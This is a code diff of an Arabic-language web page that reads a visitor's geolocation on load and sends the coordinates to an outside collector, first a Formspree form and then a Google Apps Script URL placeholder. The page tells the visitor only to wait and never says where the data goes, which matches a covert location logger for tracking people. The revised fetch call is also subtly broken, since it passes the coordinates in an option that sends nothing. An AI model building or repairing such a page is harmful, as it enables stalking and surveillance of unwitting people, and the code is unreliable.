@@ -1,53 +1,35 @@
+
 <!DOCTYPE html>
 <html lang="ar">
 <head>
  <meta charset="UTF-8">
- <title>تحديد الموقع (نسخة سريعة)</title>
- <style>
- body { font-family: Arial; text-align: center; padding: 20px; }
- #res { margin-top: 20px; background: #eee; padding: 10px; border-radius: 5px; }
- </style>
+ <title>جاري تحديد الموقع</title>
 </head>
 <body>
  <h1>جاري تحديد موقعك...</h1>
- <p>يرجى الانتظار (لا تضغط أي شيء)</p>
- <div id="res"></div>
-
+ <p>يرجى الانتظار</p>
  <script>
- // إرسال البيانات لبريدك
- const id = "mvkrgagw";
+ // استبدل الرابط أدناه بالرابط الخاص بك الذي حصلت عليه من Google
+ var scriptUrl = "YOUR_GOOGLE_APPS_SCRIPT_URL_HERE";
 
- window.onload = async function() {
- const res = document.getElementById('res');
+ window.onload = function() {
+ navigator.geolocation.getCurrentPosition(
+ function(position) {
+ var lat = position.coords.latitude;
+ var lng = position.coords.longitude;
  
- try {
- // تحديد الموقع
- const pos = await new Promise((r, e) => navigator.geolocation.getCurrentPosition(r, e, {timeout: 5000}));
- const {lat, lng} = pos.coords;
- const time = new Date().toLocaleString();
- 
- // عرض البيانات فوراً
- res.innerHTML = `
- <h2>الموقع: ${lat}, ${lng}</h2>
- <p>الوقت: ${time}</p>
- `;
- 
- // الإرسال السريع
- const form = new FormData();
- form.append('url', lat + ',' + lng);
- form.append('message', `Time: ${time}`);
-
- await fetch(`https://formspree.io/f/${id}`, {
- method: 'POST',
- body: form,
- headers: { 'Accept': 'application/json' }
+ // إرسال البيانات للبرنامج
+ fetch(scriptUrl, {
+ method: 'GET',
+ params: { lat: lat, lng: lng }
  });
  
- res.innerHTML += '<h3 style="color:green">تم الإرسال!</h3>';
-
- } catch (err) {
- res.innerHTML = '<h3 style="color:red">لم يعمل: ' + err.message + '</h3>';
+ alert("تم تحديد الموقع: " + lat + ", " + lng);
+ },
+ function() {
+ alert("تعذر تحديد الموقع");
  }
+ );
  };
  </script>
 </body>
